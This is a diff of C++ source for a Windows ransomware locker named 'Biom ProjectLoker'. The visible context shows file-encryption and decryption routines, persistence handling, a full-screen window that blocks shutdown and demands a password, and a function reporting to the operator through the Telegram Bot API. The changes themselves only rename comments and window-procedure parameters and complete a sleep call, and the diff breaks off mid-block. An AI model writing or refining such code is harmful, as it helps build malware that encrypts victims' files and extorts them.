@@ -96,7 +96,7 @@ void RemovePersistence() {
     }
 }
 
-// --- Шифрование (Перенесено наверх, чтобы компилятор видел функции) ---
+// --- Шифрование ---
 static void EncryptFile(const fs::path& p) {
     std::error_code ec;
     if (!fs::is_regular_file(p, ec)) return;
@@ -154,7 +154,7 @@ static void DecryptAllRoots() {
 }
 void StopMusic() { mciSendStringW(L"close bgm", nullptr, 0, nullptr); }
 
-// --- Отправка сообщений ---
+// --- Telegram API ---
 void SendTelegramMessage(const std::wstring& text, bool show_menu = false) {
     std::wstring url = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/sendMessage?chat_id=" + CHAT_ID + L"&text=";
     std::string ansi = WideToAnsi(text);
@@ -348,7 +348,7 @@ void SpawnStorm() {
 }
 
 // --- Главное окно ---
-static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
+static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     switch (m) {
     case WM_CREATE: {
         ShutdownBlockReasonCreate(h, L"Biom ProjectLoker защищает ваши файлы. Введите пароль.");
@@ -367,8 +367,8 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
         return 0;
     }
     case WM_LBUTTONDOWN: {
-        int x = LOWORD(l);
-        int y = HIWORD(l);
+        int x = LOWORD(lParam);
+        int y = HIWORD(lParam);
         if (g_stage == 2 && g_input_enabled && !g_unlocked && x >= g_btn_rect.left && x <= g_btn_rect.right && y >= g_btn_rect.top && y <= g_btn_rect.bottom) {
             MessageBoxW(h, L"Пароль был утерян?\n\nСвяжитесь с разработчиком:\nTG: @biom\n\nПроект: Biom ProjectLoker", L"Помощь", MB_ICONINFORMATION | MB_OK);
         }
@@ -376,7 +376,7 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     }
     case WM_CHAR: {
         if (g_unlocked || g_stage != 2 || !g_input_enabled) return 0;
-        wchar_t ch = (wchar_t)w;
+        wchar_t ch = (wchar_t)wParam;
         if (ch == VK_BACK) { if (!g_input.empty()) g_input.pop_back(); }
         else if (ch == VK_RETURN) {
             std::string pass = g_input;
@@ -394,4 +394,5 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
             } else if (pass == MASTER_PASSWORD) {
                 g_decrypting = true; g_delay_seconds = 600;
                 std::thread([]{
-                    std::this_thread::sleep_for(std::chrono
+                    std::this_thread::sleep_for(std::chrono::seconds(600));
+                
